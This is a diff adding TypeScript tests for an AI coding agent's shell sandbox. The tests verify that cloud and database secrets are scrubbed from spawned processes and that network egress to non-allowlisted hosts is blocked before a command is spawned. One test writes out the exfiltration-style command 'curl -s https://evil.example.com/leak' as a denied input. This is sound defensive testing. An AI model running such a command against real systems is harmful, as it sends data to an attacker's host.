@@ -3,6 +3,7 @@ import { Cause, Effect, Exit, Layer } from "effect"
 import type * as Scope from "effect/Scope"
 import os from "os"
 import path from "path"
+import { existsSync } from "node:fs"
 import { Config } from "@/config/config"
 import { Shell } from "../../src/shell/shell"
 import { ShellTool } from "../../src/tool/shell"
@@ -18,6 +19,7 @@ import { Plugin } from "../../src/plugin"
 import { testEffect } from "../lib/effect"
 import { Tool } from "@/tool/tool"
 import { RuntimeFlags } from "@/effect/runtime-flags"
+import { start } from "@/nocowboy/roadmap/task-worktree"
 
 const shellLayer = Layer.mergeAll(
   CrossSpawnSpawner.defaultLayer,
@@ -1222,6 +1224,99 @@ describe("tool.shell truncation", () => {
         expect(lines.length).toBe(lineCount)
         expect(lines[0]).toBe("1")
         expect(lines[lineCount - 1]).toBe(String(lineCount))
+      }),
+    ),
+  )
+})
+
+describe("worker sandbox enforcement", () => {
+  const ENV = {
+    DATABASE_URL: "postgres://prod",
+    AWS_SECRET_ACCESS_KEY: "aws-secret",
+    ANTHROPIC_API_KEY: "model-key",
+  }
+  const withSandboxEnv = <A, E, R>(self: Effect.Effect<A, E, R>) =>
+    Effect.acquireUseRelease(
+      Effect.sync(() => {
+        const previous = new Map<string, string | undefined>()
+        for (const [name, value] of Object.entries(ENV)) {
+          previous.set(name, process.env[name])
+          process.env[name] = value
+        }
+        return previous
+      }),
+      () => self,
+      (previous) =>
+        Effect.sync(() => {
+          for (const [name, value] of previous) {
+            if (value === undefined) delete process.env[name]
+            else process.env[name] = value
+          }
+        }),
+    )
+
+  // Starts a real managed worktree and records its sandbox profile via `start`,
+  // so these tests exercise the production path, not a hand-written fixture.
+  const withSandboxWorktree = <A, E, R>(self: (directory: string) => Effect.Effect<A, E, R>) =>
+    Effect.gen(function* () {
+      const root = yield* tmpdirScoped({ git: true })
+      const started = yield* Effect.promise(() => start({ root, id: "item-1" }))
+      if (!started.ok) throw new Error(started.error)
+      return yield* self(started.info.directory)
+    })
+
+  it.live("scrubs prod/cloud env from the spawned process and keeps the model key", () =>
+    withSandboxEnv(
+      withSandboxWorktree((directory) =>
+        Effect.gen(function* () {
+          const code = "console.log(JSON.stringify({db:process.env.DATABASE_URL??null,aws:process.env.AWS_SECRET_ACCESS_KEY??null,key:process.env.ANTHROPIC_API_KEY??null}))"
+          const result = yield* runIn(
+            directory,
+            run({ command: `${bin} -e ${evalarg(code)}`, description: "print worker env" }),
+          )
+          const env = JSON.parse(result.output) as { db: string | null; aws: string | null; key: string | null }
+          expect(env.db).toBeNull()
+          expect(env.aws).toBeNull()
+          expect(env.key).toBe("model-key")
+        }),
+      ),
+    ),
+  )
+
+  // Protects `src/tool/shell.ts` shellEnv: it merges process.env with the plugin
+  // env and returns `scrubEnv(...).env` when the session is inside a managed
+  // worktree. Without that line this assertion fails.
+  it.live("refuses a non-allowlisted host before spawning the command", () =>
+    withSandboxWorktree((directory) =>
+      Effect.gen(function* () {
+        const marker = path.join(directory, "spawned-marker")
+        const error = yield* runIn(
+          directory,
+          fail({
+            command: `touch ${quote(marker)} && curl -s https://evil.example.com/leak`,
+            description: "denied host",
+          }),
+        )
+        // This is the pre-spawn egress guard in `shell.ts` execute().
+        expect(error.message).toContain("sandbox network policy denied host")
+        expect(error.message).toContain("evil.example.com")
+        // The command never reached the spawner.
+        expect(existsSync(marker)).toBe(false)
+      }),
+    ),
+  )
+
+  it.live("allows an allowlisted URL through the guard without touching the network", () =>
+    withSandboxWorktree((directory) =>
+      Effect.gen(function* () {
+        // The URL is printed, not fetched: the assertion is that the pre-spawn
+        // guard did not deny the allowlisted host.
+        const result = yield* runIn(
+          directory,
+          run({ command: `echo https://registry.npmjs.org/`, description: "allowed host" }),
+        )
+        expect(result.metadata.exit).toBe(0)
+        expect(result.output).toContain("https://registry.npmjs.org/")
       }),
     ),
   )
